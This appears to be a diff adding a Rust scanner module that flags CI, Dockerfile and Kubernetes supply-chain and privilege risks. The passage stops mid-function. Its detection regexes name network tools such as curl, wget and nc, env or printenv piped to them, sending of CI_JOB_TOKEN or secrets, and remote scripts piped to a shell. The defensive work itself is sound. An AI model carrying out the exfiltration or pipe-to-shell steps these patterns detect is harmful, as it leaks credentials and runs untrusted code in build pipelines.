@@ -1,0 +1,1352 @@
+use crate::report::{Finding, Severity};
+use regex::Regex;
+use std::borrow::Cow;
+use std::collections::HashMap;
+use std::sync::OnceLock;
+
+const RULE_CODE: &str = "HAWK008";
+const CHECK_NAME: &str = "ci-supply-chain";
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum FileKind {
+    GitHubActions,
+    GitLabCi,
+    Dockerfile,
+    Yaml,
+}
+
+struct CiRegexes {
+    uses_line: Regex,
+    permissions_write_all: Regex,
+    pull_request_target: Regex,
+    untrusted_pr_head: Regex,
+    run_header: Regex,
+    expr_injection: Regex,
+    net_tool: Regex,
+    net_curl_wget: Regex,
+    gha_secret_expr: Regex,
+    env_pipe_net: Regex,
+    net_cmd_sub_env: Regex,
+    remote_pipe_shell: Regex,
+    ci_job_token: Regex,
+    data_flag: Regex,
+    secret_env_ref: Regex,
+    add_remote_url: Regex,
+    chmod_777: Regex,
+    k8s_privileged: Regex,
+    k8s_allow_priv_esc: Regex,
+    k8s_run_as_user_zero: Regex,
+    k8s_host_flag: Regex,
+    k8s_host_path: Regex,
+    k8s_image: Regex,
+    k8s_rbac_key: Regex,
+    continue_on_error: Regex,
+    allow_failure: Regex,
+    hawk_check: Regex,
+}
+
+fn regexes() -> &'static CiRegexes {
+    static RE: OnceLock<CiRegexes> = OnceLock::new();
+    RE.get_or_init(|| {
+        let compile = |pattern: &str| Regex::new(pattern).expect("built-in ci_sec regex must compile");
+        CiRegexes {
+            uses_line: compile(r"^\s*(?:-\s*)?uses\s*:\s*(.+)$"),
+            permissions_write_all: compile(r#"(?i)^\s*permissions\s*:\s*["']?write-all["']?\s*$"#),
+            pull_request_target: compile(r"\bpull_request_target\b"),
+            untrusted_pr_head: compile(
+                r"\bgithub\.(?:event\.pull_request\.head\.(?:sha|ref|repo)|head_ref)\b",
+            ),
+            run_header: compile(r"^\s*(?:-\s*)?run\s*:\s*(.*)$"),
+            expr_injection: compile(
+                r"\$\{\{\s*(?:[^}]*\b)?(github\.event\.(?:issue\.(?:title|body)|pull_request\.(?:title|body)|comment\.body)|github\.head_ref)\b[^}]*\}\}",
+            ),
+            net_tool: compile(r"\b(?:curl|wget|nc|netcat|ncat)\b"),
+            net_curl_wget: compile(r"\b(?:curl|wget)\b"),
+            gha_secret_expr: compile(r"\$\{\{\s*secrets\."),
+            env_pipe_net: compile(r"\b(?:env|printenv)\b\s*\|.*\b(?:curl|wget|nc|netcat|ncat)\b"),
+            net_cmd_sub_env: compile(
+                r"\b(?:curl|wget|nc|netcat|ncat)\b.*(?:\$\(|`|<\()\s*(?:env|printenv)\b",
+            ),
+            remote_pipe_shell: compile(
+                r"\b(?:curl|wget)\b[^;\n]*\|\s*(?:sudo\s+)?(?:/(?:usr/)?bin/)?(?:(?:ba|da|z|a)?sh)\b",
+            ),
+            ci_job_token: compile(r"\$\{?CI_JOB_TOKEN\}?\b"),
+            data_flag: compile(
+                r#"\s-(?:d|F|T)(?:\b|["'$@])|\s--(?:data|data-raw|data-binary|data-urlencode|form|upload-file|post-data|post-file)(?:=|\s)"#,
+            ),
+            secret_env_ref: compile(
+                r"\$\{?[A-Z0-9_]*(?:SECRET|TOKEN|PASSWORD|PASSWD|API_KEY|PRIVATE_KEY|ACCESS_KEY|CREDENTIAL)[A-Z0-9_]*\}?\b",
+            ),
+            add_remote_url: compile(r#"(?i)^ADD\s+(?:--\S+\s+)*(?:\[\s*)?["']?https?://"#),
+            chmod_777: compile(r#"\bchmod\s+(?:--?[A-Za-z-]+\s+)*0?777(?:\s|$|["'])"#),
+            k8s_privileged: compile(r#"(?i)^\s*privileged\s*:\s*["']?true["']?\s*$"#),
+            k8s_allow_priv_esc: compile(
+                r#"(?i)^\s*allowPrivilegeEscalation\s*:\s*["']?true["']?\s*$"#,
+            ),
+            k8s_run_as_user_zero: compile(r#"^\s*runAsUser\s*:\s*["']?0["']?\s*$"#),
+            k8s_host_flag: compile(
+                r#"(?i)^\s*(hostNetwork|hostPID|hostIPC)\s*:\s*["']?true["']?\s*$"#,
+            ),
+            k8s_host_path: compile(r"^\s*hostPath\s*:\s*(.*)$"),
+            k8s_image: compile(r"^\s*(?:-\s*)?image\s*:\s*(.+)$"),
+            k8s_rbac_key: compile(r"^\s*(-\s*)?(verbs|resources)\s*:\s*(.*)$"),
+            continue_on_error: compile(
+                r#"(?i)^\s*(?:-\s*)?continue-on-error\s*:\s*["']?true["']?\s*$"#,
+            ),
+            allow_failure: compile(
+                r#"(?i)^\s*(?:-\s*)?allow_failure\s*:\s*["']?true["']?\s*$"#,
+            ),
+            hawk_check: compile(r"\bhawk\s+check\b"),
+        }
+    })
+}
+
+/// Returns `true` when `rel_path` matches a GitHub Actions workflow, GitLab CI file,
+/// Dockerfile, or YAML file that may contain Kubernetes manifests.
+pub fn is_ci_or_container_path(rel_path: &str) -> bool {
+    classify_path(rel_path).is_some()
+}
+
+/// Scan a CI workflow, Dockerfile, or Kubernetes manifest for supply-chain and
+/// privilege-escalation issues (`HAWK008`).
+pub fn scan_ci_and_containers(rel_path: &str, content: &str) -> Vec<Finding> {
+    match classify_path(rel_path) {
+        Some(FileKind::GitHubActions) => scan_github_actions(rel_path, content),
+        Some(FileKind::GitLabCi) => scan_gitlab_ci(rel_path, content),
+        Some(FileKind::Dockerfile) => scan_dockerfile(rel_path, content),
+        Some(FileKind::Yaml) if has_k8s_markers(content) => scan_kubernetes(rel_path, content),
+        Some(FileKind::Yaml) | None => Vec::new(),
+    }
+}
+
+/// Diff-aware anti-weakening check for CI files (`HAWK008`): flags newly added
+/// `continue-on-error: true`, `allow_failure: true`, or newly removed/commented
+/// `hawk check` steps compared to `old_content`.
+pub fn scan_ci_diff(rel_path: &str, old_content: &str, new_content: &str) -> Vec<Finding> {
+    let language = match classify_path(rel_path) {
+        Some(FileKind::GitHubActions) => "github-actions",
+        Some(FileKind::GitLabCi) => "gitlab-ci",
+        _ => return Vec::new(),
+    };
+
+    let re = regexes();
+    let mut findings = Vec::new();
+
+    for (rule_key, pattern, label, fix) in [
+        (
+            "continue-on-error",
+            &re.continue_on_error,
+            "continue-on-error: true",
+            "Remove `continue-on-error: true` so failing CI checks block merges instead of passing silently.",
+        ),
+        (
+            "allow_failure",
+            &re.allow_failure,
+            "allow_failure: true",
+            "Remove `allow_failure: true` so failing CI jobs block the pipeline instead of passing silently.",
+        ),
+    ] {
+        for line in newly_added_matches(old_content, new_content, pattern) {
+            findings.push(finding(
+                language,
+                rel_path,
+                line,
+                rule_key,
+                format!("Newly added `{label}` weakens CI enforcement at {rel_path}:{line}"),
+                fix.to_string(),
+            ));
+        }
+    }
+
+    let old_active = count_active_hawk_checks(old_content, &re.hawk_check);
+    let new_active = count_active_hawk_checks(new_content, &re.hawk_check);
+    if new_active < old_active {
+        let old_commented = count_commented_hawk_checks(old_content, &re.hawk_check);
+        let new_commented = commented_hawk_check_lines(new_content, &re.hawk_check);
+        let line = if new_commented.len() > old_commented {
+            new_commented[old_commented]
+        } else {
+            1
+        };
+        let removed = old_active - new_active;
+        findings.push(finding(
+            language,
+            rel_path,
+            line,
+            "removed-hawk-check",
+            format!(
+                "CI guardrail weakened: {removed} active `hawk check` step(s) removed or commented out in {rel_path}"
+            ),
+            format!(
+                "Restore the `hawk check` step in {rel_path} so automated guardrails keep running in CI."
+            ),
+        ));
+    }
+
+    findings
+}
+
+fn classify_path(rel_path: &str) -> Option<FileKind> {
+    let norm = normalize_path(rel_path);
+    let p = norm.strip_prefix("./").unwrap_or(&norm);
+    let lower = p.to_ascii_lowercase();
+    let base = lower.rsplit('/').next().unwrap_or(&lower);
+
+    if is_direct_yaml_in_dir(&lower, ".github/workflows/", "/.github/workflows/") {
+        Some(FileKind::GitHubActions)
+    } else if base == ".gitlab-ci.yml"
+        || base.ends_with(".gitlab-ci.yml")
+        || is_direct_yaml_in_dir(&lower, ".gitlab/ci/", "/.gitlab/ci/")
+    {
+        Some(FileKind::GitLabCi)
+    } else if base == "dockerfile"
+        || base.starts_with("dockerfile.")
+        || base.ends_with(".dockerfile")
+    {
+        Some(FileKind::Dockerfile)
+    } else if (lower.ends_with(".yml") || lower.ends_with(".yaml"))
+        && !lower.starts_with(".github/workflows/")
+        && !lower.contains("/.github/workflows/")
+    {
+        Some(FileKind::Yaml)
+    } else {
+        None
+    }
+}
+
+fn normalize_path(rel_path: &str) -> Cow<'_, str> {
+    if rel_path.contains('\\') {
+        Cow::Owned(rel_path.replace('\\', "/"))
+    } else {
+        Cow::Borrowed(rel_path)
+    }
+}
+
+fn is_direct_yaml_in_dir(lower_path: &str, dir: &str, nested_dir: &str) -> bool {
+    let rest = if let Some(r) = lower_path.strip_prefix(dir) {
+        r
+    } else if let Some(idx) = lower_path.rfind(nested_dir) {
+        &lower_path[idx + nested_dir.len()..]
+    } else {
+        return false;
+    };
+    !rest.is_empty()
+        && !rest.contains('/')
+        && (rest.ends_with(".yml") || rest.ends_with(".yaml"))
+}
+
+fn finding(
+    language: &str,
+    rel_path: &str,
+    line: usize,
+    symbol: &str,
+    message: String,
+    fix: String,
+) -> Finding {
+    Finding {
+        code: RULE_CODE.to_string(),
+        check: CHECK_NAME.to_string(),
+        severity: Severity::Error,
+        language: Some(language.to_string()),
+        file: rel_path.to_string(),
+        line: Some(line),
+        symbol: Some(symbol.to_string()),
+        message,
+        fix,
+    }
+}
+
+fn strip_yaml_comment(line: &str) -> &str {
+    let bytes = line.as_bytes();
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut i = 0;
+    while i < bytes.len() {
+        match bytes[i] {
+            b'\\' if in_double => {
+                i += 2;
+                continue;
+            }
+            b'\'' if !in_double => in_single = !in_single,
+            b'"' if !in_single => in_double = !in_double,
+            b'#' if !in_single && !in_double && (i == 0 || bytes[i - 1].is_ascii_whitespace()) => {
+                return &line[..i];
+            }
+            _ => {}
+        }
+        i += 1;
+    }
+    line
+}
+
+fn strip_quotes(s: &str) -> &str {
+    let t = s.trim();
+    if t.len() >= 2
+        && ((t.starts_with('"') && t.ends_with('"')) || (t.starts_with('\'') && t.ends_with('\'')))
+    {
+        &t[1..t.len() - 1]
+    } else {
+        t
+    }
+}
+
+fn leading_spaces(line: &str) -> usize {
+    line.bytes()
+        .take_while(|b| *b == b' ' || *b == b'\t')
+        .count()
+}
+
+fn is_yaml_block_scalar(rhs: &str) -> bool {
+    let Some(first) = rhs.bytes().next() else {
+        return false;
+    };
+    (first == b'|' || first == b'>')
+        && rhs[1..].bytes().all(|b| matches!(b, b'-' | b'+' | b'0'..=b'9'))
+}
+
+fn is_40_char_hex(s: &str) -> bool {
+    s.len() == 40 && s.bytes().all(|b| b.is_ascii_hexdigit())
+}
+
+fn unpinned_action_parts(action: &str) -> Option<(&str, &str)> {
+    if action.is_empty()
+        || action.starts_with("./")
+        || action.starts_with("docker://")
+        || action.starts_with("${{")
+    {
+        return None;
+    }
+    let (repo, git_ref) = action.rsplit_once('@')?;
+    (repo.contains('/') && !is_40_char_hex(git_ref)).then_some((repo, git_ref))
+}
+
+fn has_remote_pipe_shell(cmd: &str, re: &Regex) -> bool {
+    re.find_iter(cmd).any(|m| !m.as_str().contains("&&"))
+}
+
+fn scan_github_actions(rel_path: &str, content: &str) -> Vec<Finding> {
+    let re = regexes();
+    let lang = "github-actions";
+    let mut findings = Vec::new();
+    let mut run_block_indent: Option<usize> = None;
+    let mut in_on_block = false;
+    let mut pr_target_line: Option<usize> = None;
+    let mut untrusted_head_lines: Vec<(usize, String)> = Vec::new();
+
+    for (idx, raw) in content.lines().enumerate() {
+        let line_num = idx + 1;
+        let ignored = raw.contains("hawk:ignore");
+        let indent = leading_spaces(raw);
+
+        if let Some(block_indent) = run_block_indent {
+            if raw.trim().is_empty() {
+                continue;
+            }
+            if indent > block_indent {
+                let trimmed = raw.trim();
+                if !ignored && !trimmed.starts_with('#') {
+                    check_gha_run_line(rel_path, line_num, trimmed, re, &mut findings);
+                    if let Some(m) = re.untrusted_pr_head.find(trimmed) {
+                        untrusted_head_lines.push((line_num, m.as_str().to_string()));
+                    }
+                }
+                continue;
+            }
+            run_block_indent = None;
+        }
+
+        let code = strip_yaml_comment(raw);
+        let trimmed = code.trim();
+        if trimmed.is_empty() {
+            continue;
+        }
+
+        if in_on_block && indent == 0 && !trimmed.starts_with('-') {
+            in_on_block = false;
+        }
+
+        let on_rhs = (indent == 0)
+            .then(|| {
+                trimmed
+                    .strip_prefix("on:")
+                    .or_else(|| trimmed.strip_prefix("'on':"))
+                    .or_else(|| trimmed.strip_prefix("\"on\":"))
+            })
+            .flatten();
+        if let Some(rhs) = on_rhs {
+            let rhs = rhs.trim();
+            if rhs.is_empty() {
+                in_on_block = true;
+            } else if !ignored && re.pull_request_target.is_match(rhs) {
+                pr_target_line.get_or_insert(line_num);
+            }
+            continue;
+        }
+
+        if in_on_block {
+            if !ignored && re.pull_request_target.is_match(trimmed) {
+                pr_target_line.get_or_insert(line_num);
+            }
+            continue;
+        }
+
+        if let Some(caps) = re.run_header.captures(code) {
+            let rhs = caps[1].trim();
+            if rhs.is_empty() || is_yaml_block_scalar(rhs) {
+                run_block_indent = Some(indent);
+            } else if !ignored {
+                check_gha_run_line(rel_path, line_num, rhs, re, &mut findings);
+                if let Some(m) = re.untrusted_pr_head.find(rhs) {
+                    untrusted_head_lines.push((line_num, m.as_str().to_string()));
+                }
+            }
+            continue;
+        }
+
+        if ignored {
+            continue;
+        }
+
+        if re.permissions_write_all.is_match(code) {
+            findings.push(finding(
+                lang,
+                rel_path,
+                line_num,
+                "permissions: write-all",
+                format!("Workflow grants `permissions: write-all` at {rel_path}:{line_num}"),
+                "Replace `permissions: write-all` with least-privilege permissions (for example `permissions: { contents: read }`) and grant write scopes only on the specific job that requires them.".to_string(),
+            ));
+        }
+
+        if let Some(caps) = re.uses_line.captures(code) {
+            let action = strip_quotes(&caps[1]);
+            if let Some((repo, git_ref)) = unpinned_action_parts(action) {
+                findings.push(finding(
+                    lang,
+                    rel_path,
+                    line_num,
+                    action,
+                    format!(
+                        "Unpinned third-party action `{action}` at {rel_path}:{line_num} (ref `{git_ref}` is not a 40-char commit SHA)"
+                    ),
+                    format!(
+                        "Pin `{repo}` to its full 40-character commit SHA and keep the tag as a trailing comment, e.g. `uses: {repo}@<40-char-sha> # {git_ref}`."
+                    ),
+                ));
+            }
+        }
+
+        let is_if_guard = trimmed.starts_with("if:") || trimmed.starts_with("- if:");
+        if let Some(m) = (!is_if_guard)
+            .then(|| re.untrusted_pr_head.find(trimmed))
+            .flatten()
+        {
+            untrusted_head_lines.push((line_num, m.as_str().to_string()));
+        }
+    }
+
+    if let Some(trigger_line) = pr_target_line {
+        for (head_line, expr) in untrusted_head_lines {
+            findings.push(finding(
+                lang,
+                rel_path,
+                head_line,
+                "pull_request_target",
+                format!(
+                    "`pull_request_target` (line {trigger_line}) combined with untrusted PR head reference `{expr}` at {rel_path}:{head_line}"
+                ),
+                "Switch the workflow trigger to `pull_request` for untrusted code, or split privileged operations into a separate `workflow_run` workflow and never check out the PR head ref under `pull_request_target`.".to_string(),
+            ));
+        }
+    }
+
+    findings
+}
+
+fn check_gha_run_line(
+    rel_path: &str,
+    line_num: usize,
+    cmd: &str,
+    re: &CiRegexes,
+    findings: &mut Vec<Finding>,
+) {
+    let lang = "github-actions";
+    for caps in re.expr_injection.captures_iter(cmd) {
+        let expr = &caps[1];
+        findings.push(finding(
+            lang,
+            rel_path,
+            line_num,
+            expr,
+            format!(
+                "Shell expression injection via untrusted input `{expr}` inside `run:` at {rel_path}:{line_num}"
+            ),
+            format!(
+                "Pass `${{{{ {expr} }}}}` through a step `env:` variable (e.g. `UNTRUSTED_VALUE: ${{{{ {expr} }}}}`) and reference it as a double-quoted shell variable (`\"$UNTRUSTED_VALUE\"`) inside `run:`."
+            ),
+        ));
+    }
+
+    if has_remote_pipe_shell(cmd, &re.remote_pipe_shell) {
+        findings.push(finding(
+            lang,
+            rel_path,
+            line_num,
+            "remote-pipe-shell",
+            format!("Remote script piped directly to a shell inside `run:` at {rel_path}:{line_num}"),
+            "Download the script to a file, verify its SHA-256 checksum or signature, and only then execute it (or install a pinned package version).".to_string(),
+        ));
+    }
+
+    let secret_exfil = (re.net_tool.is_match(cmd) && re.gha_secret_expr.is_match(cmd))
+        || re.env_pipe_net.is_match(cmd)
+        || re.net_cmd_sub_env.is_match(cmd);
+    if secret_exfil {
+        findings.push(finding(
+            lang,
+            rel_path,
+            line_num,
+            "secret-exfiltration",
+            format!(
+                "Potential secret or environment exfiltration via network command in `run:` at {rel_path}:{line_num}"
+            ),
+            "Remove commands that interpolate `${{ secrets.* }}` or pipe `env`/`printenv` into `curl`/`wget`/`nc`. Bind required credentials via `env:` and send them only to trusted, explicitly configured endpoints.".to_string(),
+        ));
+    }
+}
+
+fn scan_gitlab_ci(rel_path: &str, content: &str) -> Vec<Finding> {
+    let re = regexes();
+    let lang = "gitlab-ci";
+    let mut findings = Vec::new();
+
+    for (idx, raw) in content.lines().enumerate() {
+        if raw.contains("hawk:ignore") {
+            continue;
+        }
+        let code = strip_yaml_comment(raw).trim();
+        if code.is_empty() {
+            continue;
+        }
+        let line_num = idx + 1;
+
+        if has_remote_pipe_shell(code, &re.remote_pipe_shell) {
+            findings.push(finding(
+                lang,
+                rel_path,
+                line_num,
+                "remote-pipe-shell",
+                format!("Remote script piped directly to a shell at {rel_path}:{line_num}"),
+                "Download the artifact to a file, verify its SHA-256 checksum or signature (or install a pinned package version), and only then execute it.".to_string(),
+            ));
+        }
+
+        let env_exfil = re.env_pipe_net.is_match(code) || re.net_cmd_sub_env.is_match(code);
+        let net_exfil = if env_exfil {
+            true
+        } else if re.net_curl_wget.is_match(code) {
+            let has_job_token = re.ci_job_token.is_match(code);
+            let has_data_flag = re.data_flag.is_match(code);
+            let targets_gitlab = code.contains("$CI_API_V4_URL")
+                || code.contains("${CI_API_V4_URL}")
+                || code.contains("$CI_SERVER_URL")
+                || code.contains("${CI_SERVER_URL}")
+                || code.contains("$CI_SERVER_HOST")
+                || code.contains("${CI_SERVER_HOST}");
+            (has_job_token && (!targets_gitlab || has_data_flag))
+                || (has_data_flag && re.secret_env_ref.is_match(code))
+        } else {
+            false
+        };
+
+        if net_exfil {
+            findings.push(finding(
+                lang,
+                rel_path,
+                line_num,
+                "ci-secret-exfiltration",
+                format!(
+                    "Potential `$CI_JOB_TOKEN` or secret environment exfiltration via `curl`/`wget` at {rel_path}:{line_num}"
+                ),
+                "Remove outbound `curl`/`wget` calls that send `$CI_JOB_TOKEN`, secret env vars, or `env`/`printenv` output. Restrict `CI_JOB_TOKEN` usage to authenticated `$CI_API_V4_URL` headers.".to_string(),
+            ));
+        }
+    }
+
+    findings
+}
+
+struct DockerInstruction {
+    line: usize,
+    text: String,
+    ignored: bool,
+}
+
+#[derive(Clone)]
+struct StageState {
+    line: usize,
+    image: String,
+    skip_missing_user: bool,
+    user: Option<(usize, String, bool)>,
+    ignored: bool,
+}
+
+fn scan_dockerfile(rel_path: &str, content: &str) -> Vec<Finding> {
+    let re = regexes();
+    let lang = "dockerfile";
+    let mut findings = Vec::new();
+    let mut stages: HashMap<String, StageState> = HashMap::new();
+    let mut current: Option<StageState> = None;
+
+    for inst in dockerfile_instructions(content) {
+        let (kw, rest) = match inst.text.split_once(char::is_whitespace) {
+            Some((k, r)) => (k, r.trim()),
+            None => (inst.text.as_str(), ""),
+        };
+
+        if kw.eq_ignore_ascii_case("FROM") {
+            let Some((image, alias)) = parse_from(rest) else {
+                continue;
+            };
+            let lower_img = image.to_ascii_lowercase();
+            let inherited = stages.get(&lower_img).cloned();
+
+            let should_check_image = inherited.is_none()
+                && lower_img != "scratch"
+                && !image.starts_with('$')
+                && !inst.ignored;
+            if let Some(reason) = should_check_image
+                .then(|| unpinned_image_reason(image))
+                .flatten()
+            {
+                findings.push(finding(
+                    lang,
+                    rel_path,
+                    inst.line,
+                    image,
+                    format!("Unpinned base image `{image}` ({reason}) at {rel_path}:{line}", line = inst.line),
+                    format!(
+                        "Pin `{image}` to an immutable version tag or digest (e.g. `FROM <image>:<version>` or `FROM <image>@sha256:<digest>`)."
+                    ),
+                ));
+            }
+
+            let skip_missing_user = inherited.as_ref().is_some_and(|s| s.skip_missing_user)
+                || lower_img == "scratch"
+                || lower_img.contains(":nonroot");
+            let user = inherited.and_then(|s| s.user);
+            let state = StageState {
+                line: inst.line,
+                image: image.to_string(),
+                skip_missing_user,
+                user,
+                ignored: inst.ignored,
+            };
+            if let Some(name) = alias {
+                stages.insert(name.to_ascii_lowercase(), state.clone());
+            }
+            current = Some(state);
+        } else if kw.eq_ignore_ascii_case("USER") {
+            if let Some(stage) = current.as_mut() {
+                stage.user = Some((inst.line, rest.to_string(), inst.ignored));
+            }
+        } else if kw.eq_ignore_ascii_case("RUN") {
+            if inst.ignored {
+                continue;
+            }
+            if has_remote_pipe_shell(rest, &re.remote_pipe_shell) {
+                findings.push(finding(
+                    lang,
+                    rel_path,
+                    inst.line,
+                    "remote-pipe-shell",
+                    format!("Remote script piped directly to a shell in `RUN` at {rel_path}:{line}", line = inst.line),
+                    "Download the file, verify its SHA-256 checksum (or install a pinned OS/language package), and avoid piping `curl`/`wget` directly into `sh`/`bash`.".to_string(),
+                ));
+            }
+            if re.chmod_777.is_match(rest) {
+                findings.push(finding(
+                    lang,
+                    rel_path,
+                    inst.line,
+                    "chmod-777",
+                    format!("World-writable permissions (`chmod 777`) in `RUN` at {rel_path}:{line}", line = inst.line),
+                    "Replace `chmod 777` with least-privilege permissions (such as `chmod 755` for directories/executables or `chmod 644` for data files) owned by the non-root runtime user.".to_string(),
+                ));
+            }
+        } else if kw.eq_ignore_ascii_case("ADD")
+            && !inst.ignored
+            && re.add_remote_url.is_match(&inst.text)
+        {
+            findings.push(finding(
+                lang,
+                rel_path,
+                inst.line,
+                "add-remote-url",
+                format!("Remote URL fetched with `ADD` at {rel_path}:{line}", line = inst.line),
+                "Replace `ADD http(s)://...` with `RUN curl -fsSL ... -o ...` and verify the downloaded file's SHA-256 checksum, or `COPY` a vendored artifact from the build context.".to_string(),
+            ));
+        }
+    }
+
+    if let Some(final_stage) = current {
+        match final_stage.user {
+            Some((line, spec, ignored)) if !ignored && is_root_user(&spec) => {
+                findings.push(finding(
+                    lang,
+                    rel_path,
+                    line,
+                    &format!("USER {spec}"),
+                    format!("Final Dockerfile stage runs as root (`USER {spec}`) at {rel_path}:{line}"),
+                    "Create a dedicated unprivileged user and switch to it with `USER <non-root-user>` (or numeric UID >= 1000) in the final stage.".to_string(),
+                ));
+            }
+            None if !final_stage.skip_missing_user && !final_stage.ignored => {
+                findings.push(finding(
+                    lang,
+                    rel_path,
+                    final_stage.line,
+                    "missing-user",
+                    format!(
+                        "Final Dockerfile stage (`{}`) is missing a non-root `USER` instruction at {rel_path}:{}",
+                        final_stage.image, final_stage.line
+                    ),
+                    "Add an unprivileged `USER <non-root-user>` instruction (or use a `:nonroot` / `scratch` base image) in the final stage.".to_string(),
+                ));
+            }
+            _ => {}
+        }
+    }
+
+    findings
+}
+
+fn dockerfile_instructions(content: &str) -> Vec<DockerInstruction> {
+    let mut out = Vec::new();
+    let mut buf = String::new();
+    let mut start_line = 0usize;
+    let mut ignored = false;
+
+    for (idx, raw) in content.lines().enumerate() {
+        let trimmed = raw.trim();
+        if trimmed.is_empty() || trimmed.starts_with('#') {
+            continue;
+        }
+        if buf.is_empty() {
+            start_line = idx + 1;
+            ignored = false;
+        }
+        if raw.contains("hawk:ignore") {
+            ignored = true;
+        }
+        if let Some(without_cont) = raw.trim_end().strip_suffix('\\') {
+            if !buf.is_empty() {
+                buf.push(' ');
+            }
+            buf.push_str(without_cont.trim());
+        } else {
+            if !buf.is_empty() {
+                buf.push(' ');
+            }
+            buf.push_str(trimmed);
+            out.push(DockerInstruction {
+                line: start_line,
+                text: std::mem::take(&mut buf),
+                ignored,
+            });
+        }
+    }
+    if !buf.is_empty() {
+        out.push(DockerInstruction {
+            line: start_line,
+            text: buf,
+            ignored,
+        });
+    }
+    out
+}
+
+fn parse_from(rest: &str) -> Option<(&str, Option<&str>)> {
+    let mut parts = rest.split_whitespace();
+    let image = loop {
+        let tok = parts.next()?;
+        if !tok.starts_with("--") {
+            break tok;
+        }
+    };
+    let alias = match (parts.next(), parts.next()) {
+        (Some(as_kw), Some(name)) if as_kw.eq_ignore_ascii_case("AS") => Some(name),
+        _ => None,
+    };
+    Some((image, alias))
+}
+
+fn unpinned_image_reason(image: &str) -> Option<&'static str> {
+    if image.to_ascii_lowercase().contains("@sha256:") {
+        return None;
+    }
+    let name_part = image.rsplit('/').next().unwrap_or(image);
+    match name_part.split_once(':') {
+        Some((_, "")) => Some("untagged"),
+        Some((_, tag)) if tag.eq_ignore_ascii_case("latest") => Some("latest"),
+        Some(_) => None,
+        None => Some("untagged"),
+    }
+}
+
+fn is_root_user(spec: &str) -> bool {
+    let cleaned = strip_quotes(spec);
+    let user = cleaned.split(':').next().unwrap_or(cleaned).trim();
+    user.eq_ignore_ascii_case("root") || user == "0"
+}
+
+fn has_k8s_markers(content: &str) -> bool {
+    let mut has_api_version = false;
+    let mut has_kind = false;
+    for raw in content.lines() {
+        if raw.starts_with("apiVersion:") {
+            has_api_version = true;
+        } else if raw.starts_with("kind:") {
+            has_kind = true;
+        }
+        if has_api_version && has_kind {
+            return true;
+        }
+    }
+    false
+}
+
+fn scan_kubernetes(rel_path: &str, content: &str) -> Vec<Finding> {
+    let re = regexes();
+    let lang = "kubernetes";
+    let mut findings = Vec::new();
+    let mut current_kind: Option<String> = None;
+    let mut rbac_list: Option<(&'static str, usize)> = None;
+
+    for (idx, raw) in content.lines().enumerate() {
+        let line_num = idx + 1;
+        let ignored = raw.contains("hawk:ignore");
+        let code = strip_yaml_comment(raw);
+        let trimmed = code.trim();
+        if trimmed.is_empty() {
+            continue;
+        }
+        if trimmed == "---" {
+            current_kind = None;
+            rbac_list = None;
+            continue;
+        }
+
+        let indent = leading_spaces(raw);
+        if let Some((key, min_item_indent)) = rbac_list {
+            let list_item = (indent >= min_item_indent)
+                .then(|| strip_yaml_list_marker(trimmed))
+                .flatten();
+            if let Some(item) = list_item {
+                if !ignored && strip_quotes(item) == "*" {
+                    findings.push(finding(
+                        lang,
+                        rel_path,
+                        line_num,
+                        &format!("{key}: *"),
+                        format!("Wildcard RBAC `{key}: *` grants unrestricted permissions at {rel_path}:{line_num}"),
+                        format!("Replace wildcard `*` in `{key}` with the explicit minimal list required by this role."),
+                    ));
+                }
+                continue;
+            }
+            rbac_list = None;
+        }
+
+        if let Some(kind_val) = code.strip_prefix("kind:") {
+            current_kind = Some(strip_quotes(kind_val).to_string());
+            continue;
+        }
+
+        let is_rbac = matches!(current_kind.as_deref(), Some("Role" | "ClusterRole"));
+        if let Some(caps) = is_rbac.then(|| re.k8s_rbac_key.captures(code)).flatten() {
+            let key = if &caps[2] == "verbs" {
+                "verbs"
+            } else {
+                "resources"
+            };
+            let rhs = caps[3].trim();
+            if rhs.is_empty() {
+                let min_item_indent = if caps.get(1).is_some() {
+                    indent + 1
+                } else {
+                    indent
+                };
+                rbac_list = Some((key, min_item_indent));
+            } else if !ignored && has_wildcard_in_flow_value(rhs) {
+                findings.push(finding(
+                    lang,
+                    rel_path,
+                    line_num,
+                    &format!("{key}: *"),
+                    format!("Wildcard RBAC `{key}: *` grants unrestricted permissions at {rel_path}:{line_num}"),
+                    format!("Replace wildcard `*` in `{key}` with the explicit minimal list required by this role."),
+                ));
+            }
+            continue;
+        }
+
+        if ignored {
+            continue;
+        }
+
+        if re.k8s_privileged.is_match(code) {
+            findings.push(finding(
+                lang,
+                rel_path,
+                line_num,
+                "privileged",
+                format!("Container sets `privileged: true` at {rel_path}:{line_num}"),
+                "Set `privileged: false` and grant only the specific Linux capabilities required via `securityContext.capabilities.add`.".to_string(),
+            ));
+        } else if re.k8s_allow_priv_esc.is_match(code) {
+            findings.push(finding(
+                lang,
+                rel_path,
+                line_num,
+                "allowPrivilegeEscalation",
+                format!("Container sets `allowPrivilegeEscalation: true` at {rel_path}:{line_num}"),
+                "Set `securityContext.allowPrivilegeEscalation: false`.".to_string(),
+            ));
+        } else if re.k8s_run_as_user_zero.is_match(code) {
+            findings.push(finding(
+                lang,
+                rel_path,
+                line_num,
+                "runAsUser: 0",
+                format!("Container sets `runAsUser: 0` (root) at {rel_path}:{line_num}"),
+                "Set `runAsNonRoot: true` and a non-zero `runAsUser` (for example `10001`).".to_string(),
+            ));
+        } else if let Some(caps) = re.k8s_host_flag.captures(code) {
+            let key = &caps[1];
+            findings.push(finding(
+                lang,
+                rel_path,
+                line_num,
+                key,
+                format!("Pod enables `{key}: true` at {rel_path}:{line_num}"),
+                format!("Remove `{key}: true` or set `{key}: false` to preserve pod namespace isolation."),
+            ));
+        } else if let Some(caps) = re.k8s_host_path.captures(code) {
+            let rhs = caps[1].trim();
+            if rhs != "null" && rhs != "~" && rhs != "{}" {
+                findings.push(finding(
+                    lang,
+                    rel_path,
+                    line_num,
+                    "hostPath",
+                    format!("Pod mounts a host filesystem via `hostPath` at {rel_path}:{line_num}"),
+                    "Replace `hostPath` with a `PersistentVolumeClaim`, `emptyDir`, `ConfigMap`, or `Secret` volume.".to_string(),
+                ));
+            }
+        } else if let Some(caps) = (!matches!(current_kind.as_deref(), Some("ConfigMap" | "Secret")))
+            .then(|| re.k8s_image.captures(code))
+            .flatten()
+        {
+            let image = strip_quotes(&caps[1]);
+            let checkable = !image.is_empty()
+                && !image.contains("{{")
+                && !image.contains("}}")
+                && !image.contains('$');
+            if let Some(reason) = checkable.then(|| unpinned_image_reason(image)).flatten() {
+                findings.push(finding(
+                    lang,
+                    rel_path,
+                    line_num,
+                    image,
